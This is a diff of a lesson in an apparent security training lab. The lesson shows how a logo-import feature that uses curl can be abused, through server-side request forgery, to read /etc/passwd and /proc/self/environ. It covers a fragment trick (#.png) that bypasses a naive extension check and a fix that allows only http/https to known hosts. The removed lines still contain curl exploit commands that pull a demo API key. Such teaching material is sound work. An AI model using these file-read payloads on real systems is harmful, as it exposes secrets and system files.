@@ -18,36 +18,47 @@ guide-3-field: logo
 guide-3-submit: default
 guide-4-field: logo
 guide-4-submit: default
-guide-8-field: customer
-guide-9-field: secret
-guide-9-submit: default
-guide-10-field: logo
+guide-5-field: customer
+guide-6-field: secret
+guide-6-submit: default
+guide-7-field: logo
+guide-7-submit: default
+guide-8-field: logo
+guide-8-submit: default
+guide-9-field: customer
+guide-10-field: secret
 guide-10-submit: default
 guide-11-field: logo
 guide-11-submit: default
-guide-15-field: customer
-guide-16-field: secret
-guide-16-submit: default
-guide-17-field: logo
-guide-17-submit: default
-guide-18-field: logo
-guide-18-submit: default
-guide-19-field: logo
-guide-19-submit: default
-guide-20-field: logo
-guide-20-submit: default
+guide-12-field: logo
+guide-12-submit: default
+guide-1-why: Anna Berg, an ordinary customer. Her username.
+guide-2-why: Her password. She lands on Company logo, the page of the metadata lesson: a text answer is shown in the not-an-image box.
+guide-3-why: A file, not a web address. curl reads it from the worker's own disk: the box shows the account list, starting root:x:0:0:root. The trace: fetch worker (its own files).
+guide-4-why: The worker's environment. One variable per line, and LEDGERLY_API_KEY=DEMO-LEDGERLY-API-KEY-NOT-REAL among them: the key to Nordvik's books.
+guide-5-why: Naive requires a link that ends in .png, .jpg or .gif. Each mode has its own sign-in.
+guide-6-why: Her password.
+guide-7-why: The environment again: "Logos must be PNG, JPEG or GIF files." The plain link fails now.
+guide-8-why: After a # comes the fragment, which curl drops before it opens anything. The link ends in .png for the check and is the environment for the disk: the key is back.
+guide-9-why: Fixed parses the link and allows only http and https, to two host names. The same sign-in.
+guide-10-why: Her password.
+guide-11-why: The fragment trick: "We import logos from www.fjallgear.example and www.ledgerly.example." The trace: the scheme file: is not allowed. No file is opened.
+guide-12-why: A real logo from Fjallgear still saves: "Logo saved."
 cheatsheet: https://cheatsheetseries.owasp.org/cheatsheets/Server_Side_Request_Forgery_Prevention_Cheat_Sheet.html
 source: fetcher/src/variants/ssrf-file-read
 ---
 
 ## What
 
+![The A10 network: the logo import of a file:// link goes from the portal to the fetch worker, which reads its own files, no network needed](/img/diagrams/a10-ssrf-file-read.svg)
+
 The Company logo page is the one from the cloud metadata lesson: a customer pastes the address of an
 image, Nordvik's fetch worker downloads it, and when the answer is not an image the page **shows what
-came back**. The worker does the download with `curl`, and `curl` is not a web client only: it speaks
-a long list of protocols, and one of them is `file://`. Hand it `file:///etc/passwd` and it does not
-open a connection at all. It reads the file **from the worker's own disk** and returns the bytes as if
-a web server had sent them.
+came back**. The worker does the download with `curl`: the team reused the shell script ops already had
+for fetching files, because curl already handled their proxy and timeouts. And `curl` is not a web client
+only: it speaks a long list of protocols, and one of them is `file://`. Hand it `file:///etc/passwd` and it
+does not open a connection at all. It reads the file **from the worker's own disk** and returns the bytes
+as if a web server had sent them. (Node's own `fetch` refuses `file:`; reaching for curl brought it back.)
 
 So the logo import is also a file reader. `/etc/passwd` proves it. The prize is
 `/proc/self/environ`: on Linux that file is the environment of the process reading it, and an
@@ -75,134 +86,75 @@ She lands on Company logo. Paste a link that is a file, not a web address:
 file:///etc/passwd
 ```
 
-"That link is not an image", and below it the worker's account list, starting `root:x:0:0:root`. Now
-the worker's environment:
+"That link is not an image", and below it the worker's account list, starting `root:x:0:0:root`. The
+trace names no network at all: `fetch worker (its own files): curl GET file:///etc/passwd`. Now the
+worker's environment:
 
 ```victim
 file:///proc/self/environ
 ```
 
-The variables of the process are separated by NUL characters, which the page shows as `·`: the
-`PATH`, the worker's `HOSTNAME`, its listening address, and `LEDGERLY_API_KEY=DEMO-LEDGERLY-API-KEY-NOT-REAL`.
-With a real key, an attacker could call Ledgerly as Nordvik from anywhere. The same from the attacker
-box, signed in as Anna:
-
-```attacker-terminal
-curl -s -c ~/vulnerable.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://portal:3000/v/ssrf-file-read/vulnerable/login -d customer=anna.berg -d secret=midsommar-pole-7
-```
-
-```attacker-terminal
-curl -s -b ~/vulnerable.jar http://portal:3000/v/ssrf-file-read/vulnerable/account/logo --data-urlencode logo=file:///etc/passwd | grep -o 'root:x:0:0:root' | head -1
-```
-
-```attacker-terminal
-curl -s -b ~/vulnerable.jar http://portal:3000/v/ssrf-file-read/vulnerable/account/logo --data-urlencode logo=file:///proc/self/environ | grep -o 'LEDGERLY_API_KEY=DEMO-LEDGERLY-API-KEY-NOT-REAL' | head -1
-```
-
-The passwd line and then the key print. The trace strip shows the worker's `curl GET file:///…`.
+The variables of the process are separated by NUL characters, and the box puts each on a line of its own:
+the `PATH`, the worker's `HOSTNAME`, its listening address, and
+`LEDGERLY_API_KEY=DEMO-LEDGERLY-API-KEY-NOT-REAL`. With a real key, an attacker could call Ledgerly as
+Nordvik from anywhere.
 
 **2. Naive fix.** Switch to *Naive fix* (press `2`) and sign in as Anna again: each mode has its own
-sign-in. Her username:
+sign-in.
 
 ```victim
 anna.berg
 ```
 
-and her password:
-
 ```victim
 midsommar-pole-7
 ```
 
-The developer's check: a logo has to be a PNG,
-JPEG or GIF file, so the link has to end in one of those extensions. Paste the environment again:
+The developer's check: a logo has to be a PNG, JPEG or GIF file, so the link has to end in one of those
+extensions. The environment again:
 
 ```victim
 file:///proc/self/environ
 ```
 
-"Logos must be PNG, JPEG or GIF files." The check reads the link as text, and it is the whole link
-that is tested. But a URL has more parts than a path: after a `#` comes the **fragment**, which
-belongs to the client and is never sent to a server. `curl` drops it before it opens anything, so
-`file:///proc/self/environ#.png` ends in `.png` for the check and is `file:///proc/self/environ` for
-the file system:
+"Logos must be PNG, JPEG or GIF files." The check reads the link as text, and it is the whole link that is
+tested. But a URL has more parts than a path: after a `#` comes the **fragment**, which belongs to the
+client and is never sent to a server. `curl` drops it before it opens anything, so
+`file:///proc/self/environ#.png` ends in `.png` for the check and is `file:///proc/self/environ` for the
+file system:
 
 ```victim
 file:///proc/self/environ#.png
 ```
 
 The environment is back, key and all. The trace says why: `naive filter: the link ends in an image
-extension → allowed`. From the attacker box:
+extension → allowed`.
 
-```attacker-terminal
-curl -s -c ~/naive.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://portal:3000/v/ssrf-file-read/naive/login -d customer=anna.berg -d secret=midsommar-pole-7
-```
-
-```attacker-terminal
-curl -s -b ~/naive.jar http://portal:3000/v/ssrf-file-read/naive/account/logo --data-urlencode logo=file:///proc/self/environ | grep -o 'Logos must be PNG, JPEG or GIF files.'
-```
-
-```attacker-terminal
-curl -s -b ~/naive.jar http://portal:3000/v/ssrf-file-read/naive/account/logo --data-urlencode 'logo=file:///proc/self/environ#.png' | grep -o 'LEDGERLY_API_KEY=DEMO-LEDGERLY-API-KEY-NOT-REAL' | head -1
-```
-
-**3. Fixed.** Switch to *Fixed* (press `3`) and sign in as Anna again: each mode has its own
-sign-in. Her username:
+**3. Fixed.** Switch to *Fixed* (press `3`) and sign in as Anna again.
 
 ```victim
 anna.berg
 ```
 
-and her password:
-
 ```victim
 midsommar-pole-7
 ```
 
-The file links, in lower and upper case, and the
-fragment trick all get the same answer:
-
-```victim
-file:///etc/passwd
-```
+The fragment trick that got past Naive:
 
 ```victim
 file:///proc/self/environ#.png
 ```
 
-```victim
-FILE:///etc/passwd
-```
-
-"We import logos from www.fjallgear.example and www.ledgerly.example." The trace says `fixed: the
-scheme file: is not allowed → refused`, and no file was opened. A logo from a site customers do
-import from still works:
+"We import logos from www.fjallgear.example and www.ledgerly.example." `file:///etc/passwd` and
+`FILE:///etc/passwd` get the same answer. The trace says `fixed: the scheme file: is not allowed →
+refused`, and no file was opened. A logo from a site customers do import from still works:
 
 ```victim
 http://www.fjallgear.example/img/logo.png
 ```
 
-"Logo saved". From the attacker box:
-
-```attacker-terminal
-curl -s -c ~/fixed.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://portal:3000/v/ssrf-file-read/fixed/login -d customer=anna.berg -d secret=midsommar-pole-7
-```
-
-```attacker-terminal
-curl -s -b ~/fixed.jar http://portal:3000/v/ssrf-file-read/fixed/account/logo --data-urlencode logo=file:///etc/passwd | grep -o 'We import logos from www.fjallgear.example and www.ledgerly.example.'
-```
-
-```attacker-terminal
-curl -s -b ~/fixed.jar http://portal:3000/v/ssrf-file-read/fixed/account/logo --data-urlencode logo=FILE:///etc/passwd | grep -o 'We import logos from www.fjallgear.example and www.ledgerly.example.'
-```
-
-```attacker-terminal
-curl -s -b ~/fixed.jar http://portal:3000/v/ssrf-file-read/fixed/account/logo --data-urlencode 'logo=file:///proc/self/environ#.png' | grep -o 'We import logos from www.fjallgear.example and www.ledgerly.example.'
-```
-
-```attacker-terminal
-curl -s -b ~/fixed.jar http://portal:3000/v/ssrf-file-read/fixed/account/logo --data-urlencode logo=http://www.fjallgear.example/img/logo.png | grep -o 'Logo saved.'
-```
+"Logo saved", and the page shows it.
 
 ## Why
 
